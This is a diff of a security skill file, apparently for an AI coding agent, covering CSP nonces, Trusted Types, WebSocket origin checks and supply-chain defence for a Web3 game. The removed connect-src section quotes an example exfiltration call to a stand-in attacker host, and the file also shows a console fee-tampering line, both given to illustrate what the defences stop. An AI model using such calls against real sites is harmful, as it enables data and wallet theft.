@@ -26,17 +26,19 @@ metadata:
     - "**/*rate-limit*"
     - "**/next.config*"
   priority: 75
-  updated: "2026-04-01"
+  updated: "2026-05-02"
   versions:
-    nextjs: "16.2"
+    nextjs: "16.2.4"
     zod: "4.x"
     owasp: "2025"
+    trusted_types: "Baseline 2026-02 (Firefox + Safari + Chrome + Edge)"
 ---
 
 ## Context Economy
 
 > **Lazy-load rule**: Do NOT read sub-files in this skill directory upfront. Only load them when the specific topic is needed:
 > - `references/security-examples.md` — load only when needing concrete CSP, CORS, or rate limiting code examples
+> - `references/operational-defense.md` — load only for supply chain, DDoS, OpSec, mock isolation, config freezing, or `connect-src` whitelist work
 >
 > Reading all sub-files eagerly wastes context tokens and degrades response quality.
 
@@ -93,16 +95,31 @@ framework-generated `<script>` and `<style>` tags during SSR.
 - SRI is Webpack-only, not supported with Turbopack (default in Next.js 16)
 - All pages using nonces must be dynamically rendered (no ISR/SSG)
 
+**Nonce entropy (mandatory)**: MDN + OWASP require **minimum 128 bits** of CSPRNG
+output. `crypto.randomBytes(16).toString('base64')` is the canonical pattern.
+`crypto.randomUUID()` produces 122 effective bits — borderline acceptable, but
+prefer `randomBytes(16)` for explicit 128-bit guarantee. NEVER reuse a nonce
+across requests (OWASP WSTG explicitly tests for this).
+
+**Backwards-compat trick (CSP Level 1/2 fallback)**: a single policy can target
+all browser generations safely. Adding `'unsafe-inline' https:` AFTER the nonce
++ `strict-dynamic` is ignored by Level 3 browsers (which use only the nonce)
+but acts as a fallback in Level 1/2 browsers. From OWASP: this does NOT weaken
+the policy on modern browsers. CryptoDuels can opt out (we do — Saigon/mainnet
+players use modern wallets/browsers), but document the choice.
+
 Key pattern — generate nonce in `proxy.ts`, pass via `x-nonce` request header
 so Server Components can read it via `(await headers()).get('x-nonce')`:
 
 ```ts
 // src/proxy.ts
 import { NextRequest, NextResponse } from 'next/server';
+import crypto from 'node:crypto';
 import { buildCsp } from '@/security/csp-config';
 
 export function proxy(request: NextRequest) {
-  const nonce = Buffer.from(crypto.randomUUID()).toString('base64');
+  // 16 bytes = 128 bits CSPRNG (OWASP minimum) — preferred over crypto.randomUUID()
+  const nonce = crypto.randomBytes(16).toString('base64');
   const csp = buildCsp(nonce);
 
   const reqHeaders = new Headers(request.headers);
@@ -137,6 +154,13 @@ Set in `proxy.ts` (dynamic routes) and `next.config.mjs` `headers()` (static ass
 | `Cross-Origin-Opener-Policy` | `same-origin` | Process isolation |
 | `Cross-Origin-Resource-Policy` | `same-origin` | Block cross-origin resource loads |
 
+**Chess routes exception (cross-ref `chess-anti-cheat`)**: do NOT set
+`Cross-Origin-Embedder-Policy: require-corp` on `/chess/*` routes. COOP+COEP
+unlock `SharedArrayBuffer` (cross-origin isolated) which makes Stockfish WASM
+threads available to **client-side cheaters**. The chess routes intentionally
+stay non-isolated; analysis runs server-side only. COOP `same-origin` alone is
+fine — only COEP+COOP together unlocks the threaded WASM cheating vector.
+
 For the Worker (Express/raw `http`): use `helmet()` with custom CSP disabled
 (worker has no HTML). Keep HSTS, nosniff, no-referrer, frameguard.
 
@@ -166,11 +190,28 @@ this header, but non-browser tools can. Origin validation blocks **Cross-Site
 WebSocket Hijacking (CSWSH)** — an attack where a malicious page opens a WS
 connection using the victim's browser cookies/context.
 
+**Recent CSWSH CVEs (2026) — same root cause**:
+- **CVE-2026-34403** (nginx-ui, Critical): `gorilla/websocket` Upgrader with
+  `CheckOrigin` returning `true` unconditionally → attacker page hijacks admin sessions
+- **CVE-2026-22689** (Mailpit, High): `CheckOrigin: func() bool { return true }` →
+  attacker reads emails of any developer running Mailpit locally
+- Pattern: both cases left the upgrader's origin check as a no-op (default in many
+  WS libs is permissive). For `ws` (Node.js) this is `verifyClient` and there is
+  no library default — you MUST opt in. **Same lesson applies**: never deploy a
+  WS server without an explicit origin allow-list.
+
+**CryptoDuels allow-list per environment** — also include Vercel preview deploys
+(`*.vercel.app`) for staging tests; production uses only the canonical domain:
+
 ```ts
 // apps/worker/src/ws/origin-validator.ts
 import type { IncomingMessage } from 'http';
 
-const ALLOWED_WS_ORIGINS = new Set(
+// Production: canonical only. Preview/staging: also accept *.vercel.app
+// (Vercel preview URLs are unique per deployment, regex is the only safe match).
+const VERCEL_PREVIEW = /^https:\/\/cryptoduels-[a-z0-9-]+\.vercel\.app$/;
+
+const STATIC_ALLOWED = new Set(
   process.env.NODE_ENV === 'production'
     ? ['https://cryptoduels.gg']
     : ['https://cryptoduels.gg', 'http://localhost:3000']
@@ -178,8 +219,11 @@ const ALLOWED_WS_ORIGINS = new Set(
 
 export function isOriginAllowed(req: IncomingMessage): boolean {
   const origin = req.headers.origin;
-  if (!origin) return false; // reject missing origin in production
-  return ALLOWED_WS_ORIGINS.has(origin);
+  if (typeof origin !== 'string') return false; // reject missing origin
+  if (STATIC_ALLOWED.has(origin)) return true;
+  // Allow Vercel previews only on the staging worker (NODE_ENV=staging)
+  if (process.env.NODE_ENV === 'staging' && VERCEL_PREVIEW.test(origin)) return true;
+  return false;
 }
 ```
 
@@ -304,6 +348,46 @@ React auto-escapes all rendered strings. Dangerous patterns to avoid:
 The nonce-based CSP blocks any injected `<script>` tags even if one of the above
 is accidentally introduced.
 
+## Trusted Types (DOM XSS — Baseline 2026)
+
+**Trusted Types** went **Baseline cross-browser** in Feb 2026 (Chrome/Edge 83+,
+Firefox 144+, Safari 18.4+). It's a browser-enforced safety net: any assignment
+to dangerous sinks (`innerHTML`, `Document.write`, `script.src`, etc.) is
+blocked unless the value comes from a registered Trusted Types policy.
+
+**Why it complements nonce CSP**: nonce CSP blocks **injected `<script>` tags**;
+Trusted Types blocks **DOM-API-driven XSS** that bypasses CSP. React wraps
+`innerHTML` internally and is compatible by default; third-party libs may
+break, so Google recommends a **report-only rollout** first.
+
+**CSP directives** (start as `Content-Security-Policy-Report-Only`):
+
+```
+trusted-types default react react-dom dompurify;
+require-trusted-types-for 'script';
+```
+
+**DOMPurify policy** (canonical for user-controlled HTML — RNS names, future
+profile bios, chat in chess if added):
+
+```ts
+// apps/web/src/security/trusted-types.ts
+import DOMPurify from 'dompurify';
+
+if (typeof window !== 'undefined' && window.trustedTypes?.createPolicy) {
+  window.trustedTypes.createPolicy('dompurify', {
+    createHTML: (input: string) => DOMPurify.sanitize(input),
+  });
+}
+// Usage: element.innerHTML = policy.createHTML(userBio) — raw strings throw
+```
+
+**CryptoDuels gotchas**: Sentry Replay needs its own policy (`sentry-replay`)
+in the allow-list. GSAP SplitText may use `innerHTML` — verify in report-only
+first. Wagmi/viem are pure TS, no policy needed. DOMPurify is **not** the
+sanitizer — Trusted Types only enforces "value passed through a policy"; a
+no-op `createHTML` defeats the protection.
+
 ## CSRF for WebSocket
 
 Traditional CSRF does not apply to CryptoDuels WebSocket because:
@@ -333,6 +417,10 @@ the first handshake message.
 | 13 | `helmet()` applied to any HTTP endpoints on the worker | Worker |
 | 14 | `npm audit` gate in CI pipeline | Both |
 | 15 | SIWE nonce consumed on first use (no replay) | Worker |
+| 16 | CSP nonce uses `crypto.randomBytes(16)` (≥128 bits) | Frontend |
+| 17 | `require-trusted-types-for 'script'` in CSP (start report-only) | Frontend |
+| 18 | NO COEP+COOP isolation on `/chess/*` routes (anti-WASM-thread) | Frontend |
+| 19 | Vercel preview WS allow-list scoped to staging worker only | Worker |
 
 ## Anti-Patterns
 
@@ -354,168 +442,30 @@ the first handshake message.
 | `cacheComponents` + nonce CSP | Inline `<head>` scripts lose nonce — incompatible |
 | `'unsafe-eval'` in production CSP | Opens script injection; use `'wasm-unsafe-eval'` for WebAssembly only |
 | Unencrypted `ws://` in production | Eavesdropping and MITM — always `wss://` with TLS 1.2+ |
+| WS upgrader `verifyClient` returning `true` always | Same root cause as CVE-2026-34403 / CVE-2026-22689 — CSWSH |
+| `crypto.randomUUID()` for nonces | 122 bits effective; OWASP minimum is 128. Use `crypto.randomBytes(16)` |
+| Trusted Types policy that returns input unchanged | Defeats the whole point — `createHTML` must actually sanitize |
+| `Cross-Origin-Embedder-Policy: require-corp` on `/chess/*` | Unlocks `SharedArrayBuffer` → enables threaded Stockfish WASM cheating |
+| SRI on Webpack-only when using Turbopack | Next.js 16 default is Turbopack — SRI integration is unsupported there |
 
-## Mock Data Isolation
+## Operational Defense (split-out)
 
-Mock files (fake balances, fixture duel results, test VRF seeds) **must never execute in production**. Every mock file must call `assertMockMode()` at **module scope** (not inside a function):
+The following topics live in `references/operational-defense.md` — load it
+**only** when working on these specific concerns:
 
-```ts
-// packages/shared/src/testing/assert-mock-mode.ts
-export const assertMockMode = (): void => {
-  if (process.env.NODE_ENV === 'production') {
-    throw new Error('Mock data loaded in production — critical security violation');
-  }
-};
-```
-
-**Where**: `__mocks__/*.ts`, `**/fixtures/*.ts`, `**/test-data/*.ts`, any file exporting `MOCK_`/`FAKE_`/`STUB_` values.
-
-**CI check**: grep mock files for `assertMockMode()` — fail build if missing.
-
-**Anti-pattern**: `process.env.NODE_ENV !== 'production' ? await import('./mocks') : null` — dynamic imports are NOT reliably tree-shaken. The module-scope guard is the only reliable defense.
-
-## Static Config Freezing
-
-Game registries, tier configs, fee tables, contract addresses — use `Object.freeze()` + `as const` at point of definition. Without freezing, a player can mutate exported objects via browser console (`FEE_TABLE.tier1.bps = 0`).
-
-For nested objects, use a recursive `deepFreeze()` utility (`Object.freeze()` is shallow).
-
-| Config to freeze | Location |
-|-----------------|----------|
-| Game registry | `packages/shared/src/config/game-registry.ts` |
-| Tier config | `packages/shared/src/config/tier-config.ts` |
-| Fee tables | `packages/shared/src/config/fee-tables.ts` |
-| Contract addresses | `packages/shared/src/config/addresses.ts` |
-| WS message type enums | `packages/shared/src/ws/message-types.ts` |
-
-## Supply Chain Defense
-
-A compromised dependency can drain every connected wallet. The Ledger Connect Kit hack (Dec 2023, ~$600K stolen) started with a compromised npm account that published a version containing a wallet drainer. CryptoDuels handles real money — supply chain is a critical attack surface.
-
-### Pin Critical Web3 Dependencies
-
-**Exact versions (no `^`) for any package that touches private keys, signatures, or wallet connections:**
-
-```jsonc
-// package.json — these MUST be pinned
-{
-  "viem": "2.31.1",           // NOT "^2.31.1"
-  "wagmi": "2.15.4",          // NOT "^2.15.4"
-  "@sky-mavis/tanto-widget": "0.5.0"  // NOT "^0.5.0"
-}
-```
-
-**Why**: A `^` range auto-installs patch/minor updates. If the package's npm account is compromised, `pnpm install` on the next deploy silently pulls the malicious version. Pinning forces explicit, reviewable upgrades.
-
-**Other deps** (React, Tailwind, Zod, etc.) can use `^` — they don't handle keys/signatures and are harder to weaponize.
-
-### CI Audit Gate
-
-```bash
-# Add to CI pipeline (when CI exists)
-pnpm audit --audit-level=high
-```
-
-If any dependency has a HIGH or CRITICAL advisory, the pipeline fails. This catches known vulnerabilities before deploy — not zero-days, but covers the common case.
-
-### Real-Time Monitoring
-
-- **Socket.dev GitHub App**: installs in 2 minutes, comments on PRs when a dependency introduces a known supply chain risk (typosquatting, install scripts, obfuscated code, maintainer takeover). Free for open source, paid for private repos.
-- Reviews new and updated deps automatically — catches what `pnpm audit` misses (audit only covers CVEs, not behavioral risks).
-
-### Lockfile Policy
-
-- `pnpm-lock.yaml` is **ALWAYS committed** — never in `.gitignore`
-- The lockfile pins exact resolved versions for the entire dependency tree
-- Without it, `pnpm install` resolves fresh versions → supply chain risk window
-- CI should use `pnpm install --frozen-lockfile` to fail if lockfile is out of sync
-
-### Suspicious Transitive Dependency Audit
-
-When reviewing dependency changes (Dependabot PRs, manual upgrades):
-
-```bash
-# Check why a suspicious package is in the tree
-pnpm why <package-name>
-
-# Example: unexpected crypto package appeared
-pnpm why crypto-browserify
-```
-
-Look for: packages with install scripts (`preinstall`, `postinstall`), packages with very few downloads, packages that changed maintainer recently, packages with obfuscated code.
-
----
-
-## connect-src Whitelist
-
-The CSP `connect-src` directive controls which URLs the browser can fetch/connect to. For a Web3 app that handles real money, this is the last line of defense against injected drainer scripts that try to exfiltrate data to attacker-controlled servers.
-
-### Allowed Origins (Production)
-
-```
-connect-src 'self' wss://ws.cryptoduels.gg https://api-gateway.skymavis.com https://*.sentry.io
-```
-
-| Origin | Purpose |
-|--------|---------|
-| `'self'` | Same-origin API calls, static assets |
-| `wss://ws.cryptoduels.gg` | Worker WebSocket (matchmaking, game state) |
-| `https://api-gateway.skymavis.com` | Ronin RPC via Sky Mavis gateway |
-| `https://*.sentry.io` | Error tracking |
-
-**Everything else is blocked.** If an XSS payload or compromised dependency tries to `fetch('https://attacker.com/drain')`, the browser refuses the request.
-
-### Implementation
-
-In the CSP builder (`buildCsp` function in `proxy.ts`):
-
-```ts
-const connectSrc = [
-  "'self'",
-  process.env.NEXT_PUBLIC_WS_URL!,        // wss://ws.cryptoduels.gg
-  'https://api-gateway.skymavis.com',      // Ronin RPC
-  'https://*.sentry.io',                   // Error tracking
-].join(' ');
-```
-
-### Development Override
-
-In dev, also allow `ws://localhost:*` and `http://localhost:*` for local worker and HMR. Never allow `*` or `https:` (wildcard scheme) — defeats the purpose entirely.
-
-### When Adding New Services
-
-If a new third-party service needs browser connectivity (analytics, feature flags, etc.):
-1. Add the exact origin to the CSP builder
-2. Document why it's needed in this section
-3. Prefer server-side proxying over direct browser→third-party connections
-
----
-
-## DDoS Defense Stack
-
-Gaming was the #1 targeted sector for DDoS in 2025 (94% YoY increase per Cloudflare). CryptoDuels needs layered defense:
-
-| Layer | Defense | Config |
-|-------|---------|--------|
-| **Edge** | Cloudflare Spectrum for WS protection (free tier covers 1 domain). Alternative: Cloudflare Proxy in front of Railway | Spectrum on `wss://ws.cryptoduels.gg` |
-| **Connection** | Max 3 WS connections per IP, idle timeout 60s, max message size 4KB | Enforced in upgrade handler (see `ws-protocol` skill) |
-| **Application** | Per-player rate limit (Redis sliding window, already covered above) + per-IP rate limit (60 msg/min) | Per-IP uses same Redis sliding window, key: `rl:ip:{ip}:global` |
-| **Infrastructure** | Railway auto-scaling, health checks trigger failover | `healthcheckPath: /health` in `railway.toml` |
-
-Per-IP rate limiting is separate from per-player: an unauthenticated attacker can flood connections before SIWE auth completes. The IP limit catches this.
-
-## Operational Security (OpSec)
-
-| Rule | Detail |
-|------|--------|
-| Key sharing | NEVER share operator private key via Slack/Discord/email |
-| Key storage | Railway sealed environment variables (encrypted at rest, not visible in logs) |
-| Deployer key | Hardware wallet (Ledger) for mainnet. Testnet can use hot wallet |
-| npm supply chain | Verify packages before install: `pnpm why <package>`, check maintainer, check Socket.dev alerts |
-| Account 2FA | Enable 2FA on GitHub, npm, Railway, Vercel — all accounts with deploy access |
-| Admin operations | Multisig for admin operations post-MVP (see `gnosis-safe-multisig` skill) |
-
-**Lesson from Munchables hack (2024)**: insider threat is real. A developer with deploy access inserted a backdoor. Multisig ensures no single person can execute admin operations unilaterally.
+- **Mock Data Isolation** — `assertMockMode()` at module scope; production
+  never loads `__mocks__/`, `fixtures/`, or `MOCK_`/`FAKE_` files.
+- **Static Config Freezing** — `Object.freeze()` + `deepFreeze()` for game
+  registry, tier config, fee tables, contract addresses.
+- **Supply Chain Defense** — pin viem/wagmi/tanto-widget exact (no `^`),
+  `pnpm audit --audit-level=high` in CI, Socket.dev, lockfile policy,
+  `pnpm why` for transitive audits.
+- **`connect-src` Whitelist** — production allow-list (worker WS, Ronin
+  gateway, Sentry), dev override rules, additions checklist.
+- **DDoS Defense Stack** — Cloudflare edge, per-IP rate limiting, Railway
+  auto-scaling.
+- **Operational Security (OpSec)** — key sharing/storage rules, hardware
+  wallet for mainnet deploys, 2FA, multisig admin ops post-MVP.
 
 ## Reference Map
 
@@ -527,5 +477,19 @@ Per-IP rate limiting is separate from per-player: an unauthenticated attacker ca
 | `data-validation-patterns` | Full Zod patterns, transform chains, error formatting |
 | `zod-4` | Zod 4 breaking changes, new validation patterns |
 | `nextjs-rate-limiting-protection` | Next.js-specific rate limiting at the edge/proxy layer |
+| `chess-anti-cheat` | Why `/chess/*` MUST stay non-cross-origin-isolated (no COEP) |
+| `ws-protocol` | Full WS server setup, heartbeat, SIWE flow |
+| `sentry` | Trusted Types policy registration for Sentry Replay |
 
 Full code examples: `references/security-examples.md`
+
+---
+
+## Verified 2026-05-02
+
+- Next.js 16.2.4: `proxy.ts` is canonical (not `middleware.ts`).
+- Trusted Types: **Baseline cross-browser** since Feb 2026 (Chrome/Edge 83+, Firefox 144+, Safari 18.4+). Start in report-only mode.
+- CVEs Mar–Apr 2026: CVE-2026-34403 (nginx-ui), CVE-2026-22689 (Mailpit) — both CSWSH from `CheckOrigin: true`. Reinforces our `verifyClient` allow-list.
+- OWASP CSP guidance unchanged: nonce + `strict-dynamic` + `object-src 'none'` + `base-uri 'none'` remains gold standard.
+- SRI on Turbopack: still NOT supported. Mitigations: pin first-party deps, no third-party scripts loaded directly.
+- Sentry CVEs (10.46→10.50.x): out of scope — see `sentry` skill.
